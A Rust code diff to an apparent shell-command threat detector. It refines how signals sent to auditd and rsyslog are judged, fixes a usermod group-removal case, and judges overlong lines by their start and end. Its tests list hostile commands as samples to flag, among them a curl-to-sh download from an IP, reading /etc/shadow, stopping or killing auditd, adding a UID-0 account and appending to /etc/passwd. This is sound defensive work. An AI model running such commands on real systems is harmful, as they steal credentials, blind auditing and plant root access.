@@ -14,7 +14,7 @@ use serde::Serialize;
 
 use crate::fsys::Root;
 use crate::sys::preload::Level;
-use crate::sys::suspect::{base, start_of, SHELLS, STARTERS, TEMP, VALUED};
+use crate::sys::suspect::{base, start_of, JUDGED, SHELLS, STARTERS, TEMP, VALUED};
 use crate::util::sanitize;
 
 /// One command.
@@ -349,6 +349,14 @@ fn off_sign(unit: &str) -> Option<Why> {
     }
 }
 
+/// Whether pkill, killall or `systemctl kill` is told to send a signal that ends no service: 0 only looks whether it
+/// is there, at HUP auditd and rsyslog read their settings again or open their logs anew, at USR1 auditd starts a
+/// new log. (pkill's -s is a session.)
+fn harmless_signal(name: &str, a: Args) -> bool {
+    let named = a.value(if name == "pkill" { '\0' } else { 's' }, "--signal");
+    named.into_iter().chain(a.all().filter_map(|w| w.strip_prefix('-'))).any(|s| matches!(s.to_ascii_uppercase().trim_start_matches("SIG"), "0" | "HUP" | "1" | "USR1" | "10" | "USR2" | "12" | "CONT" | "18" | "WINCH" | "28"))
+}
+
 /// Tools that have one use on a server, by a part of their name.
 const TOOLS: &[(&str, Why)] = &[
     ("linpeas", FINDS_WAYS), ("peass-ng", FINDS_WAYS), ("linenum", FINDS_WAYS), ("linux-exploit-suggester", FINDS_WAYS), ("linux-smart-enumeration", FINDS_WAYS),
@@ -425,7 +433,7 @@ fn program_signs(name: &str, a: Args, out: &mut Vec<Why>) {
         "aa-teardown" | "aa-disable" => add(!help, Review, "switches AppArmor off, or a profile of it (T1685)"),
         "systemctl" => {
             let mut w = a.plain();
-            if w.next().is_some_and(|v| matches!(v, "stop" | "disable" | "mask" | "kill")) {
+            if w.next().is_some_and(|v| matches!(v, "stop" | "disable" | "mask") || v == "kill" && !harmless_signal(name, a)) {
                 out.extend(w.filter_map(off_sign));
             }
         }
@@ -435,7 +443,7 @@ fn program_signs(name: &str, a: Args, out: &mut Vec<Why>) {
                 out.extend(a.plain().next().and_then(off_sign));
             }
         }
-        "pkill" | "killall" => out.extend(a.plain().filter_map(off_sign)),
+        "pkill" | "killall" if !harmless_signal(name, a) => out.extend(a.plain().filter_map(off_sign)),
         "auditctl" => {
             add(a.value('e', "") == Some("0"), Alert, "switches auditing off (T1685.004)");
             add(a.holds("-D"), Alert, "deletes the audit rules (T1685.004)");
@@ -474,7 +482,9 @@ fn program_signs(name: &str, a: Args, out: &mut Vec<Why>) {
             if a.value('u', "--uid") == Some("0") {
                 out.push(SECOND_ROOT);
             }
-            if a.value('G', "--groups").is_some_and(admins) {
+            // -r takes the account out of the groups; it can stand among the letters in front of G (-rG), not after it
+            let leaves = a.holds("--remove") || a.all().filter_map(|w| w.strip_prefix('-')).any(|w| w.chars().take_while(|c| "armoLU".contains(*c)).any(|c| c == 'r'));
+            if !leaves && a.value('G', "--groups").is_some_and(admins) {
                 out.push(GROWS);
             }
         }
@@ -646,9 +656,21 @@ fn words_signs(name: &str, a: Args, from: &[String], out: &mut Vec<Why>) {
     }
 }
 
-/// What a command line shows, the most telling sign of all.
+/// What a command line shows, the most telling sign of all. Of one that is too long to be judged whole the start and
+/// the end are, and it is worth a look by itself where neither shows anything.
 pub fn judge(line: &str) -> (Level, String) {
-    let line = start_of(line);
+    let start = judge_part(start_of(line));
+    if line.len() <= JUDGED {
+        return start;
+    }
+    let from = (line.len() - JUDGED..line.len()).find(|i| line.is_char_boundary(*i)).unwrap_or(line.len());
+    let end = judge_part(&line[from..]);
+    let worst = if end.0 < start.0 { end } else { start };
+    if worst.0 < Level::Info { worst } else { (Level::Review, format!("the line is {} KB long, and only its start and its end were judged, each by itself: look at the whole of it", line.len() / 1024)) }
+}
+
+/// [`judge`] for a line, or a part of one, that is judged whole.
+fn judge_part(line: &str) -> (Level, String) {
     let mut own = Vec::new();
     own_signs(line, DEPTH, &mut own);
     let own = own.into_iter().map(|(l, w)| (l, w.to_string()));
@@ -885,6 +907,17 @@ mod tests {
         for c in ["ls -la", "vim /etc/nginx/nginx.conf", "sudo apt update", "git commit -m 'remove history -x'", "systemctl restart nginx", "cat /etc/passwd", "grep -r password /var/log/syslog", "touch newfile", "firm -x", "ssh -p 22 host", "docker run -v /srv:/data img"] {
             assert_eq!(judge(c), (Level::Info, String::new()), "{c}");
         }
+        // behind more filler than is judged of one line, and with nothing but filler
+        let long = "é".repeat(JUDGED / 2 + 5);
+        for (c, l, t) in [
+            (format!(": {long} ; curl http://203.0.113.9/a.sh | sh"), Level::Alert, "T1059.004"),
+            (format!("cat /etc/shadow ; : {long}"), Level::Alert, "T1003.008"),
+            (format!("echo {long} | base64 -d | bash"), Level::Review, "decodes base64"),
+            (format!(": {long} ; history -c ; : {long}"), Level::Review, "KB long, and only its start and its end were judged"),
+        ] {
+            let (lv, why) = judge(&c);
+            assert!(lv == l && why.contains(t), "{}: {lv:?} {why}", c.replace(&long, "…"));
+        }
     }
 
     /// Ordinary administration raises nothing, not even for a look: package work, git, containers, automation,
@@ -915,6 +948,9 @@ sudo usermod -aG docker $USER
 sudo usermod -s /bin/zsh alice
 sudo usermod -L bob
 sudo gpasswd -d eve wheel
+sudo usermod -rG wheel eve
+usermod -r -G sudo eve
+usermod --remove --groups wheel eve
 kubectl get pods -A -o wide
 kubectl exec -it web-0 -- sh
 kubectl logs -f deploy/api --since=1h
@@ -959,6 +995,15 @@ vim ~/.ssh/authorized_keys
 chmod 600 ~/.ssh/authorized_keys && chmod 700 ~/.ssh
 systemctl restart nginx php8.3-fpm
 systemctl status auditd
+sudo pkill -HUP auditd
+pkill -USR1 auditd
+pkill --signal SIGUSR2 auditd
+pkill -hup -x auditd
+pkill -0 auditd
+killall -s HUP rsyslogd
+killall -1 rsyslogd
+systemctl kill -s HUP rsyslog.service
+systemctl kill --signal=HUP auditd
 sudo service auditd restart
 systemctl enable --now firewalld
 systemctl disable --now apache2
@@ -1033,7 +1078,7 @@ for h in web1 web2; do ssh $h uptime; done
             (Review, "empties the journal", &["journalctl --rotate; journalctl --vacuum-time=1s", "journalctl --vacuum-size=1K"]),
             (Review, "switches SELinux to permissive", &["setenforce 0", "sudo setenforce Permissive"]),
             (Review, "switches SELinux off", &["sed -i 's/SELINUX=enforcing/SELINUX=disabled/' /etc/selinux/config"]),
-            (Alert, "stops the audit log", &["service auditd stop", "systemctl stop auditd", "systemctl mask auditd.service", "sudo systemctl disable --now auditd", "/etc/init.d/auditd stop", "pkill auditd"]),
+            (Alert, "stops the audit log", &["service auditd stop", "systemctl stop auditd", "systemctl mask auditd.service", "sudo systemctl disable --now auditd", "/etc/init.d/auditd stop", "pkill auditd", "pkill -9 auditd", "pkill -ABRT auditd", "pkill -s 1 auditd", "killall -s KILL auditd", "systemctl kill auditd", "systemctl kill -s SIGSEGV auditd.service", "systemctl stop auditd --signal=HUP"]),
             (Alert, "switches auditing off", &["auditctl -e 0", "auditctl -e0"]),
             (Alert, "deletes the audit rules", &["auditctl -D"]),
             (Review, "stops the system's log", &["systemctl stop rsyslog", "service rsyslog stop"]),
@@ -1049,7 +1094,7 @@ for h in web1 web2; do ssh $h uptime; done
             (Review, "makes a program run with its owner's rights", &["chmod 4755 /usr/local/bin/x", "chmod u+s /bin/bash", "chmod +s x", "chmod 06755 x", "chmod ug+xs x", "cp /bin/bash /var/x && chmod 4777 /var/x", "install -o root -m 4755 x /usr/local/bin/x"]),
             (Review, "gives a program a part of root's rights", &["setcap cap_setuid+ep /usr/bin/python3.12"]),
             (Review, "makes an account", &["useradd eve", "adduser eve", "adduser --disabled-password --gecos '' eve", "useradd -r -s /usr/sbin/nologin svc"]),
-            (Review, "makes somebody an administrator", &["usermod -aG sudo eve", "sudo usermod -a -G adm,wheel eve", "usermod --append --groups sudo eve", "gpasswd -a eve wheel", "adduser eve sudo", "useradd -m -G wheel eve", "groupmems -g wheel -a eve"]),
+            (Review, "makes somebody an administrator", &["usermod -aG sudo eve", "sudo usermod -a -G adm,wheel eve", "usermod --append --groups sudo eve", "usermod -aGwheel,docker,render eve", "usermod -s /bin/bash -d/srv/r -G wheel eve", "gpasswd -a eve wheel", "adduser eve sudo", "useradd -m -G wheel eve", "groupmems -g wheel -a eve"]),
             (Alert, "root's UID 0", &["useradd -o -u 0 -g 0 toor", "usermod -o -u 0 eve"]),
             (Alert, "writes into the lists of accounts by hand", &["echo 'x:x:0:0::/root:/bin/bash' >> /etc/passwd"]),
             (Review, "lets an account in without a password", &["passwd -d root"]),
